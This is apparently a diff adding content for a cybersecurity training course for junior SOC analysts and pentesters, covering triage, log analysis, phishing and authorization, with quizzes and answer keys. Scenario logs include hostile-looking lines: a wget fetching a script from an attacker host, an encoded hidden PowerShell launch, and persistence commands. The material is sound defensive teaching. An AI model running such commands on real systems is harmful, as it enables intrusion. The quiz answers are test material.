@@ -1,0 +1,1159 @@
+=== 6ee1fd27adb083dd
+SOC analyst (L1)
+
+=== 9515368373787b57
+Sorting alerts, finding an attack in logs and escalating an incident correctly.
+
+=== ad5c0728d3ff806f
+Sorting alerts (triage)
+
+=== d534ef6b95a432d7
+The main job of a SOC analyst is to respond to every alert quickly and with good reasons. For each alert, answer three questions:
+
+1. **Is this a real attack?** A *true positive* is a real threat; a *false positive* is a rule that fired by mistake; a *benign true positive* is a rule that fired correctly, but the action is allowed (for example, an administrator's scanner).
+2. **How serious is it?** Severity = impact × likelihood. A successful login, a privileged account or spread across several hosts are signs of a high level.
+3. **Who should get it next?** An L1 analyst does not close the incident alone: they collect evidence, run the first playbook steps and pass it to L2 with a *clear conclusion*.
+
+> A good escalation: "480 failed attempts on 'admin' from 203.0.113.45, successful login at 02:14, then a new user was created. The host is isolated from the network."
+
+Always check the context: have you seen this IP before, where the user usually logs in from, how important the host is.
+
+=== 79d555a1b0803ebb
+Reading logs
+
+=== 99a7572c952aea8d
+A log answers the questions "who, what, when, from where". The most common sources:
+
+| Source | What it shows | Key fields |
+|---|---|---|
+| Linux `/var/log/auth.log` | SSH and sudo | `Failed password`, `Accepted`, IP, user |
+| Windows Security | Logins | 4624 (successful), 4625 (failed), 4720 (new account) |
+| Web server access log | HTTP requests | IP, method, path, response code, User-Agent |
+| DNS / proxy | External connections | Domain, time, volume |
+
+Build a **timeline**: put the events in time order and describe each step in one line. The time on all systems must be synchronized through **NTP**, otherwise logs from different systems can't be matched up.
+
+Watch for these signs: many `4625` events in a short time, a night login from an unusual country, DNS requests at regular intervals (*beaconing*).
+
+=== 6e5aeaac32af1505
+Incident response stages
+
+=== 608d2ad4f07fddab
+According to NIST SP 800-61, incident response has four stages:
+
+1. **Preparation**: playbooks, a contact list and log collection are set up in advance.
+2. **Detection and analysis**: confirm the alert, determine the scope, preserve the evidence.
+3. **Containment, eradication, recovery**: first stop the spread (isolate the host, block the account), then remove the cause (malicious file, backdoor), then restore the service safely.
+4. **Post-incident review**: what worked, what didn't, which rule or process we change.
+
+Two important rules: **don't destroy evidence** (shutting down a host wipes the traces in memory, so isolate it from the network instead) and **record every action with its time**.
+
+=== 2f2a2a4e39f5e85b
+Attacks a SOC sees
+
+=== 9620016910cc6d40
+- **Brute force**: many passwords against one account. Sign: one IP, one user, many failures.
+- **Password spraying**: one or two popular passwords against many accounts. Sign: one IP, *many* users, few attempts per user, so lockout rules don't trigger.
+- **Phishing**: a fake domain (`paypa1.com`), an SPF/DKIM failure, an attachment with a double extension (`invoice.pdf.exe`).
+- **Beaconing**: malware contacts the command server at regular intervals.
+- **Lateral movement**: one account logs in to many hosts in a short time (RDP 3389, SMB 445).
+
+For each attack, collect **IOCs** (indicators of compromise): IP, domain, file hash, URL. You need them to check and block other hosts.
+
+=== 4d40ab450f346c55
+What does event 4625 in the Windows Security log mean?
+
+=== 7756b605634df273
+Successful login
+
+=== dbedff5dfb3d7cbf
+Failed login attempt
+
+=== b103643508e3c228
+A new account was created
+
+=== c47a58226463bedd
+System restart
+
+=== d3722e611f659143
+4625 is a failed login. 4624 is successful, 4720 is a new account.
+
+=== f3cc81d0a048be5e
+Hundreds of 4625 events from one IP in a short time, then 4624 from the same IP. What does this sequence mean?
+
+=== c0b3089f8153d337
+The user remembered their password, so there is no risk
+
+=== 806d58b48a030e8d
+Password guessing probably succeeded: treat the account as compromised and investigate
+
+=== fc35a483ce11bf0c
+The account was locked automatically
+
+=== 67656c531c84e34f
+The system restarted after an update
+
+=== 400263054973ba18
+4624 after many 4625 events is a classic sign of compromise: the guessing worked. The account is checked and restricted right away.
+
+=== 612dd7475c97ec2e
+How does password spraying differ from brute force?
+
+=== fcbb13c68882ef02
+It is done only over SSH
+
+=== 290e22c7fcaf1ad3
+It cracks password hashes offline
+
+=== 780afcc9e6255ac9
+It tries one popular password on many accounts
+
+=== e0b20e8026235ca8
+It is possible only from the internal network
+
+=== 1e965ed0f13d25b3
+Spraying makes few attempts per account, so it never reaches the lockout threshold.
+
+=== c06d2017383cd525
+Why does spraying slip past the rule "lock out after 5 failures", and how do you catch it?
+
+=== 85161c5784f7cb57
+Each account gets fewer attempts than the threshold; you need a rule that counts failures across many different accounts from one source
+
+=== 7e2f566be03bc072
+It uses encrypted traffic; it can only be caught by decrypting TLS
+
+=== b278e37693033be7
+It happens only at night; night logins should be banned
+
+=== 002155b36b84c3ea
+The passwords are correct, so it can't be caught
+
+=== 96e29dfb0e2f7363
+Count by source, not by account: 1-2 failures on 50 different accounts from one IP is a sign of spraying.
+
+=== 2f67e72f7cc4a137
+What is a "false positive"?
+
+=== 466b2fac2037ec04
+The rule fired, but there is no real threat
+
+=== dabcc9fd7ba54c88
+There was an attack, but the rule did not fire
+
+=== fb57884c05b7d4e1
+A confirmed attack
+
+=== cd435794686eff62
+A repeated alert
+
+=== 443b5dff7f45f6b1
+If there was an attack and the rule stayed silent, that is a false negative, and it is far more dangerous.
+
+=== 3f6d7c7b2278149c
+One rule produces 400 false positives a day. What is the best solution?
+
+=== 7f309fdd045fa954
+Turn the rule off completely so the noise disappears
+
+=== 769da16f5981b8ba
+Write a script that closes these alerts automatically
+
+=== deeca9eaecfa26bb
+Do nothing: many alerts is a good thing
+
+=== b092488ff4bb7d56
+Tune the rule: exclude known safe sources and change the threshold, so a real attack doesn't go unnoticed
+
+=== 5b4628140557d5c8
+Turning it off or auto-closing trades false positives for false negatives, which is worse. Reduce the noise by tuning.
+
+=== 13a9a6cd75a3e83d
+A ransom note appeared on an employee's computer. What is the right first step?
+
+=== b9674d5a2117936c
+Shut the computer down right away
+
+=== 989972fa93aeb450
+Write to the extortionists
+
+=== 386b6bcb29e00fa0
+Copy the files to another disk
+
+=== cb01635b6845c4c9
+Isolate the host from the network and escalate
+
+=== b217f7dc86a880f5
+Isolation stops the spread and preserves the traces in memory; shutting down wipes them.
+
+=== d0f6dc92dd892e23
+Why should you isolate the computer from the network rather than shut it down?
+
+=== 34842282780c88be
+Shutting down costs more
+
+=== 74f01005cace5118
+An isolated computer will recover on its own
+
+=== f12d9addad2d3beb
+Isolation stops the spread and preserves the traces in memory (processes, connections, sometimes keys); shutting down wipes them
+
+=== dda1a709690a5601
+There is no difference
+
+=== d08daf759c82707d
+RAM is the most valuable evidence: processes and network connections disappear when the power goes off.
+
+=== a912fef63f10efd0
+Which sign looks most like beaconing?
+
+=== b61bf03c357eabf1
+One large file was downloaded
+
+=== 9d48b0958c07262b
+A DNS request to a rare domain every 60 seconds
+
+=== a376ad98753be9f0
+Many web pages during working hours
+
+=== 0b6a97fd724f1d3b
+Many requests to a printer
+
+=== fd18c2b2072381cb
+Malware contacts the command server at regular, "machine-like" intervals.
+
+=== 7806fa57c83e1236
+Why is a regular interval an important sign, when browsers also send many requests?
+
+=== 3210ff47c65bba81
+People and ordinary programs work unevenly; an exact repeat every 60 seconds is machine automation, for example a call to C2
+
+=== de44d0a4d77df598
+Regular requests are always malicious
+
+=== 080cf84b41290b6e
+Browsers don't use DNS
+
+=== 29be8b5382bd1c2b
+The interval doesn't matter, only the volume does
+
+=== 936e34a79f6212b5
+But be careful: update services also call out regularly. So check both the reputation and the rarity of the domain.
+
+=== b6bfc2c95258d31b
+What is the main job of a SIEM?
+
+=== bf393540801a4d50
+Delete malicious files
+
+=== 5714efa7fc0110f1
+Store passwords
+
+=== a3f282e9f4029073
+Collect logs in one place and correlate them
+
+=== a03a3b298bd9cde0
+Encrypt traffic
+
+=== 4a29d3accedf60ac
+A SIEM combines sources and raises alerts using correlation rules.
+
+=== 14b283d553c3b44b
+Which situation shows up not in a single log source, but only through correlation in a SIEM?
+
+=== bb1d1f1bf923d751
+A disk filled up on one server
+
+=== 2f3a2ab3d852d16c
+A VPN login, and 2 minutes later a mail login with the same account from another country (impossible travel)
+
+=== 0fe38398f99d6c66
+A single 4625 event
+
+=== 6e5aba4150a08043
+The antivirus database updated
+
+=== a4667a2f693d30ae
+A conclusion that appears only when you link the logs of two different systems (VPN and mail) is the essence of correlation.
+
+=== a488ced1734c0b6a
+Which port does RDP use?
+
+=== 3461c9906b089067
+3389
+
+=== 12c6fc06c99a4623
+22
+
+=== ac9c957760424d46
+445
+
+=== c5b76da3e608d34e
+53
+
+=== 4a2ebd464e8c56d9
+3389 is RDP, 22 is SSH, 445 is SMB, 53 is DNS.
+
+=== 1aa87e3ab5dbd7af
+In the internal network, one account connected to 15 different hosts on port 3389 within 10 minutes. What does this look like?
+
+=== a6d32c7d1c3c420b
+An ordinary working day
+
+=== b5e2658893085061
+A printer problem
+
+=== aa9c92182d1784c9
+Lateral movement: the attacker moves through the network with a compromised account
+
+=== 3cc0c539bbb917bd
+A DNS error
+
+=== d54f08b257ba939d
+A person usually connects over RDP to 1-2 hosts. Many hosts in a short time is a sign of spreading, especially if the account doesn't normally do this.
+
+=== ba3e88c008df1a1f
+Which of these is NOT an IOC?
+
+=== 683583d63ffe8a95
+The SHA-256 hash of a malicious file
+
+=== f146c542d5a38581
+The IP of a command server
+
+=== d5ac71561b4dfc34
+A phishing domain
+
+=== 75ffd6dc0e2bda55
+An employee's job title
+
+=== b996c667077a631c
+An IOC is a technical sign that you can search for and block on other systems.
+
+=== 0703056a555ef279
+Why shouldn't you rely only on lists of file hashes and IP addresses?
+
+=== a217a000818d1084
+They are too long
+
+=== b3e823172eeb5755
+The attacker changes one byte of the file and the hash is new, takes a new server and the IP is new; so you also need behavioral signs (TTPs)
+
+=== 21eaaa95b8e1863b
+A SIEM can't store hashes and IPs
+
+=== 91177d5b936f7740
+They work only on Linux
+
+=== 18bcd9b3553b3831
+In the "Pyramid of Pain", changing a hash and an IP is cheap for the attacker, but changing their working methods (TTPs) is expensive.
+
+=== 220dccce10a8790c
+Why must the time on all servers be synchronized through NTP?
+
+=== 93ceb5bf08c59a39
+The volume of logs goes down
+
+=== d19cd57e0ee0915b
+So that logs from different systems can be merged into one timeline
+
+=== 4f360a9bcb7a1a6d
+Passwords are checked faster
+
+=== 258e5b3c1a3e13ee
+It is needed only for certificates
+
+=== 6f66616fbcf514c1
+Even a difference of a few minutes breaks the sequence of events.
+
+=== 4bb545e03e69f1ef
+The web server's clock is 7 minutes behind. The firewall log shows a connection at 10:02, and the web server log shows a shell upload at 09:56. What is the right conclusion?
+
+=== eb618886b19d3a95
+The upload came before the connection, so it's a different attacker
+
+=== dd136608c61ad38a
+One of the logs was forged
+
+=== ed157053dbcc9a1e
+The firewall log can't be trusted
+
+=== 25581a3893f4c492
+Corrected for the clock (09:56 + 7 min = 10:03), the upload comes after the connection: it is one attack chain
+
+=== b799947dc60bb7b9
+Unsynchronized clocks lead to false conclusions. Without NTP, you have to measure the offset and correct each source.
+
+=== e8f0466b535c133e
+Where can you see which server the email really came from?
+
+=== 3b0389b4687cf30b
+The "From" field
+
+=== 58df54e5718f6e34
+The email subject
+
+=== 364c236a5e8d2870
+The "Received" headers and the SPF/DKIM result
+
+=== 3222913a43b99567
+The logo in the signature
+
+=== c5199ab2a18c8d05
+"From" is easy to forge; the Received chain and the SPF/DKIM checks are written by servers.
+
+=== cbda1e76cf57fd1d
+The email says `SPF: pass`, and the sender is `security@mybank.example.login-check.example`. Is the email safe?
+
+=== 5493cd90c7099fd9
+Yes, SPF pass means the email is from the bank
+
+=== acd63d910b651892
+Yes, because the address contains mybank.example
+
+=== 4a0f9a6d0e1f0b74
+No: SPF only confirms that the server may send on behalf of the domain; the real domain is login-check.example, and it may belong to the attacker
+
+=== b8497e0638fd09b0
+SPF doesn't check anything at all
+
+=== 2b9814bd3e33890d
+Read a domain from the right: the last parts show the real owner. An attacker can easily set up SPF on their own domain.
+
+=== e09a34d12de7ae28
+Yesterday at 03:00 there was a successful VPN login with the director's account. The director is on vacation and says "I didn't log in". The MFA push was approved. What is the most likely explanation?
+
+=== fac878b413c1cfa4
+MFA can't be hacked, so the director forgot
+
+=== 9322bf5d3caffe24
+An MFA fatigue attack (push bombing): the attacker knew the password and sent many pushes, and the director accidentally approved one
+
+=== d94eb1c310f5ee25
+A VPN server error
+
+=== c332c409ca6e43e8
+A time zone error
+
+=== b8330d9931d37225
+Mass push sending is a known technique. Defense: number matching and a push limit.
+
+=== ee10b20a9ace3f4d
+What do you do first?
+
+=== cc0274a93e9bdb58
+Warn the director and close the alert
+
+=== 50757619b06c3c43
+Turn off MFA, since it didn't help anyway
+
+=== 114a22d008fdfc0e
+Change the password, revoke all sessions and check the logs for what was done during the VPN session
+
+=== c68b7ba4b6ec1b20
+Shut down the VPN for the whole company
+
+=== 3999f6b5bf329143
+The attacker has the password, so you change it and cut the active sessions; then you find out where they went through the VPN.
+
+=== 29a0a36a3dd8bf3d
+The command `powershell.exe -nop -w hidden -enc SQBFAFgA...` was launched by the process `WINWORD.EXE`. Why is this serious?
+
+=== cfec9306835ba85b
+A Word document used a macro to run an encoded command in a hidden window: a typical phishing attachment chain
+
+=== 788c748d52f86973
+PowerShell is always malicious, any launch of it is an attack
+
+=== 91e8346dfc067dd2
+It's a normal Office update
+
+=== 5d30747ec7323f56
+Only the -nop parameter is dangerous, the rest is fine
+
+=== 71f116b49d1b60a3
+The parent process matters: Word doesn't normally launch PowerShell. `-enc` hides the command in base64, `-w hidden` hides the window.
+
+=== d079242fca656195
+What is most useful to check next?
+
+=== c0c46f0d4815f019
+The Word version
+
+=== 52e96a79c93327ae
+The user's job title
+
+=== 0fbde72aeba075ea
+Reboot the computer and watch
+
+=== e29f5a4bf65d8566
+Decode the `-enc` from base64, understand what was downloaded and from where, and search for those IOCs on other hosts
+
+=== d5aad5e69ed75269
+An encoded command is usually a loader for the next stage: the URL and file name in it are the key to finding other victims.
+
+=== 523f81a959b79c18
+On a file server, 20,000 files got the extension `.locked` within 5 minutes, all from the SMB session of the user `j.saidova`. The antivirus on her computer found nothing. What is the conclusion?
+
+=== 1fbc9335ff3452ba
+The antivirus is silent, so there is no threat
+
+=== 2c8b72adca9b5c0b
+The user is renaming files
+
+=== 85486d41ac45be23
+Ransomware is running from another host and encrypting the network drive with j.saidova's account; block the account and cut the SMB sessions
+
+=== 4e1dd8d266e31868
+The file server is updating
+
+=== c1f86a20456e92cc
+Encryption can run over the network from another machine using a stolen account. Behavior (fast mass changes) is more reliable than antivirus.
+
+=== 3f16efb8155bcb11
+The source of the SMB session is `10.0.4.77`, while j.saidova's computer is `10.0.2.15`. What does this confirm?
+
+=== 5720b440ed880a2a
+j.saidova works from two computers, which is normal
+
+=== 08e576b18676c46d
+The credentials were stolen, and encryption is running from 10.0.4.77: that is the host to isolate
+
+=== 67bb18f000f90baf
+It's a DHCP error
+
+=== 9d70d85567e03f79
+The file server itself was hacked
+
+=== cdd2eb266b266bdf
+An account and a host are different things. The source IP shows which machine to isolate.
+
+=== c0cb5faf30e5fd6b
+A host sends 200 MB of DNS traffic a day; the requests look like `a9f3k2...x7.data.cdn-sync.example`, with long random subdomains. What could this be?
+
+=== 936b372034b1d653
+Normal CDN operation
+
+=== cb1d49a09a977071
+The DNS cache is full
+
+=== 592ec79333725db5
+Ads in a browser extension
+
+=== ca9ef81e3df5ccfe
+DNS tunneling: data is encoded into subdomain names and carried out (exfiltration), or it is a C2 channel
+
+=== f35e698a2e188a64
+An ordinary host spends a few MB a day on DNS. Long, high-entropy subdomains and a large volume are signs of a tunnel.
+
+=== 34e7b62d41612e98
+Why does the attacker choose DNS?
+
+=== 6746a14676d19b6c
+DNS is allowed out of almost any network and is rarely inspected in depth
+
+=== d8b929c68c1ae03f
+DNS is faster than other protocols
+
+=== a0fa833705889fcc
+DNS is always encrypted, so it can't be seen
+
+=== a568e77fa38af569
+DNS requests can't be logged anywhere
+
+=== d870e51c5117aaa1
+The firewall leaves 53 open, but few people analyze the content of DNS. Defense: collect DNS logs and allow only the internal resolver.
+
+=== 65878e83c5a93bae
+The service account `svc-backup` logs in to 40 servers every night at 02:00, which matches the backup schedule. Today it also logged in to the domain controller `dc01` and copied the file `ntds.dit`. Your assessment?
+
+=== 04e0b84841b557c1
+Benign: the backup runs every day
+
+=== ddc53c9a00bb5688
+The daily logins are benign, but copying ntds.dit (the domain's password database) is not part of the backup job; this is a true positive: escalate
+
+=== 4d9cb5f4b81a985d
+False positive: the rule is badly written
+
+=== cdd0adb6e9a9ef8a
+Nothing: service accounts aren't checked
+
+=== 6f244bbffc72ce07
+Spotting one unusual action against a familiar background is the main L1 skill. ntds.dit holds the hashes of all domain accounts.
+
+=== 57f21a1e580e793e
+Why is this incident critical?
+
+=== d0f7f77f18c8ee8a
+The file is big and the disk will fill up
+
+=== 05ca49459bc205f2
+The backup will be delayed by a day
+
+=== 720561f909dd5835
+From ntds.dit the attacker gets the hashes of all domain accounts and can act as any of them, including the domain admin
+
+=== dd2672f45aacbe72
+The service account's password is hard to change
+
+=== d3aecdf567497d5e
+A leak of the domain controller database means the whole domain is considered compromised: all privileged passwords and the krbtgt key are changed.
+
+=== f42d7d9f218658b9
+Night SSH login
+
+=== 39503f246e22a689
+You are the L1 analyst on duty. The SIEM raised an alert "Many failed SSH logins" from the server `web-01`. An excerpt from `/var/log/auth.log`:
+
+```
+02:11:04 sshd: Failed password for admin from 203.0.113.45 port 51122
+02:11:05 sshd: Failed password for admin from 203.0.113.45 port 51124
+   ... (476 more lines like these) ...
+02:14:37 sshd: Accepted password for admin from 203.0.113.45 port 52990
+02:15:10 sudo: admin : COMMAND=/usr/sbin/useradd -m backup2
+02:15:41 sudo: admin : COMMAND=/usr/bin/crontab -e
+```
+
+The `admin` account is normally used only during working hours from the office IP.
+
+=== 01080e8d5f315c4f
+What happened, judging by the logs?
+
+=== 1cff8063ab27c025
+The administrator forgot the password
+
+=== 9906f991da456979
+A failed brute force, no risk
+
+=== b0f5678604cdbdc2
+The brute force succeeded, and the attacker is active in the system
+
+=== 549c5fbaded6e59f
+A monitoring scanner fired
+
+=== ed583461c11921d6
+"Accepted" after 478 failures, followed right away by sudo commands, means compromise.
+
+=== e49237cfa2ee3117
+How do you rate the severity of the incident?
+
+=== 1a0e4c6bfbeaef6c
+High/critical: a successful login and privileged actions
+
+=== c584224a03424fa9
+Low: these are only attempts
+
+=== 33fff21977bc783e
+Medium: because it's at night
+
+=== ebdbcf265b34dfe9
+No need to rate it, L2 will decide
+
+=== 80ecea35c85fa422
+A confirmed login + root rights + a new account = the highest level. L1 also gives an initial rating.
+
+=== 4c09144ee913462e
+The SIEM added context:
+
+```
+host  web-01         role: production web server (customer site)
+user  admin          group: sudo
+ip    203.0.113.45   first seen: today 02:10, reputation: brute force source
+```
+
+=== f9cef2bdc92129b4
+You judged the event harmless and closed the alert. At 02:16 the attacker logged in again, this time as `backup2`: now two accounts are compromised.
+
+=== 2b5be6ee23cee551
+What do you do first?
+
+=== 06e185e976a30806
+Shut down the server
+
+=== 44d3efb54abef0bc
+Contain it by the playbook: block the IP, disable admin and backup2 or isolate the host, and notify L2
+
+=== 96d516446fffc23d
+Scan the attacker's IP in return
+
+=== a51351a85a2c8fe2
+Ask the administrator in the morning
+
+=== 90ba5e42eb6a32eb
+Containment stops the spread and keeps the evidence. A counterattack is illegal and dangerous.
+
+=== 5910ce5f2bbfe26b
+While you were assessing, new lines arrived:
+
+```
+02:16:02 sshd: Accepted password for backup2 from 203.0.113.45 port 53311
+02:16:40 sudo: backup2 : COMMAND=/usr/bin/wget http://198.51.100.23/m.sh
+```
+
+=== ca40d599f5ef51ff
+Because of the low rating, the alert stayed in the general queue. Meanwhile the attacker downloaded the script `m.sh` from an external server: the incident is growing.
+
+=== cd6654d1bb787735
+What do you check next to understand the attacker's actions?
+
+=== e549ffa675303e5c
+Only whether the site works
+
+=== 3b68bec4ad4d5d0c
+Free disk space
+
+=== 8148c6703adec7ee
+Printer logs on other servers
+
+=== 438758a494bc7ee6
+crontab and ~/.ssh/authorized_keys (persistence), the backup2 account, the bash history, connections to other hosts
+
+=== 8acf92477589dd7a
+A crontab edit and a new account are signs of persistence; you also need to check for spreading.
+
+=== 5c80e4e02b197882
+The EDR showed one more connection:
+
+```
+02:17:55 web-01 → 10.0.1.12:22  ssh  user=admin
+```
+
+> L2: "For the report I need to know: how can he come back, and where did he manage to get to?"
+
+=== 9594bdfd58c66020
+The first step did not stop the attack and gave the attacker time: he cleaned `auth.log` and deleted his files from `/tmp`. Now the analysis relies on partly restored logs.
+
+=== 36f2a6a3c332880f
+Suspicious invoice
+
+=== ac7331d1aa71c5c6
+An accounting employee forwarded an email as "suspicious". From the headers:
+
+```
+From: "PayPal Billing" <billing@paypa1-secure.com>
+Subject: Your account is suspended - confirm within 24 hours
+Received-SPF: fail (domain of paypa1-secure.com does not designate 198.51.100.7)
+Attachment: invoice_0391.pdf.exe
+Link: http://paypa1-secure.com/login
+```
+
+The email arrived this morning to 37 employees.
+
+=== 24c6214a3a72f1b7
+What is your conclusion?
+
+=== 752aae0b76ba51a3
+A real PayPal email
+
+=== cadfb5be2a34aac0
+Phishing
+
+=== b1b19dce8651b49e
+Spam, but harmless
+
+=== a2d98857a92c2e64
+It can't be determined
+
+=== c591d4b07c741fcc
+Several independent signs lead to one conclusion.
+
+=== 37797c5362088eb7
+Which evidence will you list as the main points in the report?
+
+=== 344d02bbd6b11395
+Only the urgent subject line
+
+=== 1e9a4c2998f1c28b
+Only the quality of the logo
+
+=== 44c71a0156e869ad
+The email is too short
+
+=== b397f5610b40d0b8
+SPF fail, a lookalike domain (paypa1), a .exe attachment with a double extension, an HTTP link
+
+=== ba9dfb9a85d6d750
+Technical signs can be verified and give IOCs for blocking.
+
+=== de9c3abf04f37e91
+Sandbox result:
+
+```
+file      invoice_0391.pdf.exe
+sha256    9f2c…a71e
+behavior  connects to 198.51.100.7:443, writes to the Run key
+verdict   malicious (trojan / loader)
+```
+
+=== 4c739f6d005280e2
+After the email was judged safe, two more employees opened the attachment. Later the sandbox identified it as a trojan.
+
+=== 849ece0dc4cd4469
+What do you do now?
+
+=== d11a5398acfd723c
+Use the mail and proxy logs to find who received, opened or clicked it; delete the email from mailboxes, block the domain and the hash
+
+=== f73e9e2861e003f2
+Reply only to this employee
+
+=== ae38d2c8aaf94234
+Write to all 37 "don't click" and wait
+
+=== b3dc8071c860fda2
+Archive the email and close the case
+
+=== 994a7ccbf328bff7
+Determining the scope and removing the email from all mailboxes is the main containment.
+
+=== 8ae13a1d14092968
+Three more employees forwarded the same email as "suspicious". One of them writes:
+
+> "Can I open the invoice? The client is waiting for a reply."
+
+=== 942eca419d3613b6
+Evidence in the report (only the subject line, the logo or the length) is not good enough for blocking: the domain and the hash didn't make it into the lists, and the emails keep getting through the filter.
+
+=== 912ad128368b8916
+One employee clicked the link and entered their password. What are the right measures?
+
+=== 7306a7346462dc5f
+It's enough to warn the employee
+
+=== 6715096cf8fbd173
+Replace the computer
+
+=== acd2d5f5c65b83d2
+Change the password, revoke all sessions, check the MFA and mail rules (forwarding), and look at the login logs
+
+=== 4a9507b347e02e48
+Just run the antivirus
+
+=== b9049f90dc9596e4
+The attacker can log in with the password and set up a hidden mail forwarding rule.
+
+=== 504abaca3efa2386
+Mail, proxy and EDR logs:
+
+```
+mail   37 recipients, 6 opened the email
+proxy  09:42 b.nazarova → http://paypa1-secure.com/login   POST 1.2 KB
+edr    09:47 a.tursunov: invoice_0391.pdf.exe launched → host isolated
+```
+
+=== 271902079a6ca3fb
+The emails stayed in the mailboxes and the domain was not blocked: at 09:42 one more employee opened the link and sent their data to the login form.
+
+=== 421815b2b19eea42
+Find the sources of brute force
+
+=== f7d3f1c016798143
+Write a function `solve(lines, limit)`. `lines` is a list of auth.log lines. In every line with `Failed password`, the IP address comes after the word `from`.
+
+Return a list of IPs that have **at least `limit`** failed attempts: in descending order of attempts, and for ties in alphabetical order of the IP string. Ignore lines without `Failed password`.
+
+=== 3e066fe152ec0378
+`0 ≤ len(lines) ≤ 5000`; `1 ≤ limit ≤ 100`.
+
+=== 198b813880a1bbb6
+Pentester (junior)
+
+=== a13627f85fb0efba
+Working within authorization, finding vulnerabilities and writing a clear report about them.
+
+=== 60a532f7cacedd0d
+Authorization and scope
+
+=== 8f85cbfa995ee3d8
+A pentester and a criminal use the same tools. There is one difference: **written authorization**.
+
+Before work starts, these must be agreed:
+
+- **Scope**: which domains, IP ranges and applications are tested. What is not on the list is not tested.
+- **Rules of Engagement**: working hours, allowed methods (DoS and social engineering are usually forbidden), how data is handled.
+- **Stop conditions**: who to call right away if a critical vulnerability or traces of another attacker are found.
+
+If you find a system outside the scope during a test, **do not test** it: tell the client. The goal is proof, not damage: to confirm a vulnerability, touch the minimum of data.
+
+=== 9fed0416b0806b4f
+Methodology
+
+=== a521d1cc6533b921
+A pentest goes in stages, and each one gives data for the next:
+
+1. **Reconnaissance**: passive (DNS records, certificate logs, open sources) and active (direct requests).
+2. **Scanning and enumeration**: open ports, services and versions: `nmap -sV`. Every service is a possible entry point.
+3. **Exploitation**: careful confirmation of a found vulnerability.
+4. **Post-exploitation**: *show* the possibility of privilege escalation and moving to other systems.
+5. **Report**: the most important result for the client.
+
+At every step, record the command, the time, the result and a screenshot. You can't write the report from memory later.
+
+=== 5c67146b65405bd6
+Testing web applications
+
+=== 6a1279000713d560
+The most common classes from the OWASP Top 10:
+
+- **Broken Access Control / IDOR**: change `id=1043` to `1042` in the URL and see someone else's data. Cause: the server doesn't check who owns the object.
+- **Injection (SQLi)**: user input ends up in the query text. Defense: parameterized queries.
+- **XSS**: injecting someone else's script into a page. *Reflected* is in a link, *stored* is saved on the server and shown to others.
+- **Authentication flaws**: password guessing with no limits, session token leakage.
+
+When testing, use two test accounts (A and B): use session A to access B's objects. This is the most correct way to confirm an IDOR safely.
+
+=== 9e350a020e15b3c6
+How to describe a finding
+
+=== 84abb62326ef45d6
+A good finding lets a developer read it, reproduce it and fix it:
+
+- **Title**: "IDOR in the Invoices API: reading any customer's invoice".
+- **Severity**: by CVSS (for example, 8.1 High) and a short justification.
+- **Impact**: in business language: "the names, addresses and payment amounts of all customers are exposed".
+- **Steps to reproduce**: with exact requests.
+- **Evidence**: request/response, screenshot (personal data hidden).
+- **Fix**: be specific: "on the server, check invoice.owner_id == session.user_id in every request".
+
+At the start of the report, put a one-page summary for management: the three most dangerous findings and the overall state.
+
+=== 20d5713b0edd4e0f
+What is absolutely required before testing a client's server?
+
+=== 98cf24e5d9c31c7f
+A good VPN
+
+=== 1a186e294b23eaff
+A verbal agreement
+
+=== e03d9a1f1dc4b9a7
+Written authorization and an agreed scope
+
+=== 225c15dcbb53ec83
+The server's IP address
+
+=== 78d4d720e1a1649d
+A test without written authorization is an offense, even with good intentions.
+
+=== cd87596c97e34526
+The client's IT manager said by phone: "Feel free to test the whole network." Is that enough?
+
+=== 813459f3fa59ef80
+Yes, the manager's consent is enough
+
+=== b86bcfb7446aa61b
+Yes, if the call is recorded
+
+=== b0a230757dbff29b
+Yes, because the intentions are good
+
+=== 850c568dbed92a37
+No: authorization must be in writing, with a clear scope and the signature of an authorized person; if the system belongs to a third party (hosting, cloud), its rules also apply
+
+=== 210eed32d8963a09
+The manager may not own the servers or may lack the authority. "The whole network" is not a scope.
+
+=== b82716dedf2219b6
+Which of these is passive reconnaissance?
+
+=== 5b17bda3dd1d5d4d
+Searching for subdomains in certificate logs (crt.sh)
+
+=== 40fa77ef8b6e6914
+nmap port scanning
+
+=== 05f230a6e4dc22a7
+Password guessing on a login form
+
+=== 8cf6008534d197dc
+Fuzzing a website
+
+=== 9403a4cc36f3e643
+Passive reconnaissance sends no requests directly to the target system.
+
+=== b26e43908b8058ff
+crt.sh turned up `vpn-old.client.example` and `dev-api.client.example`. Why is this finding valuable?
+
+=== e459510bcd7395b1
+They have fresh certificates, so they're safe
+
+=== 370ab32a5a739cab
+Old and dev systems are often forgotten, not updated and weakly protected: if they are in scope, they are the first candidates
+
+=== 0ed03806dc660a95
+It's just marketing information
+
+=== d12906b0737cb053
+Subdomains with certificates can't be tested
+
+=== 3af53324f79581af
+Certificate logs publicly record every issued certificate: that is exactly where forgotten systems are found. But first confirm that they are in scope.
+
+=== 97c46b3aaa885e35
+What does `nmap -sV` do?
+
+=== c08619c63b4e6d4e
+Automatically exploits vulnerabilities
+
+=== fc8c3cc1c6bbd19d
+Detects services and versions on open ports
+
+=== a732b8903f49af8f
+Only sends a ping
+
+=== c95351e35ec37cc9
+Encrypts traffic
+
+=== 3158dbe98747def9
+Once you know the version, you can look for the vulnerabilities (CVEs) known for it.
+
+=== e2ba02122e06614d
+`nmap -sV` showed `Apache 2.4.49`. What is the right next step?
+
+=== 3f666f0a214019e7
+Confirm the version another way (a banner can lie), study the CVEs for it and safely check within the RoE
+
+=== 366e44aee7c9f5b8
+Immediately run the first exploit found on the internet
+
+=== fe79c583f9036668
+The version is known: it's enough to write "vulnerable" in the report
+
+=== 37aee83f73937bd8
+Load the server and see how stable it is
+
+=== 521a3eb3754dde94
+The version in a banner is sometimes changed, and fixes are sometimes backported. An unfamiliar exploit can crash the system.
+
+=== 929ff59ba6236a0c
+You change `/profile?id=17` to `id=18` and see someone else's profile. What kind of vulnerability is this?
+
+=== 1033a06316f7ff19
+XSS
+
+=== efdcba0fe786b2be
+CSRF
+
+=== 0b806fffed72b073
+SQL injection
+
+=== 77fca267fecd44cd
+IDOR (Broken Access Control)
+
+=== 9dcd0b253ad8824b
+The server doesn't check whether the object belongs to the current user.
+
+=== 2601954b23fad629
+A developer says: "We replaced the IDs with UUIDs, there is no more IDOR." Do you agree?
+
+=== 07d8acd0cc9adfbb
+Yes, a UUID can't be guessed
+
+=== f12487dfe233d6b6
+Yes, if the API works over HTTPS
+
+=== 73a846b1d5c714fb
+No: UUIDs leak through links, logs or other API responses; the server must still check the object's owner on every request
+
+=== 4e18094ef82fa671
+No, because a UUID is too short
+
+=== fd9384168a07b1ee
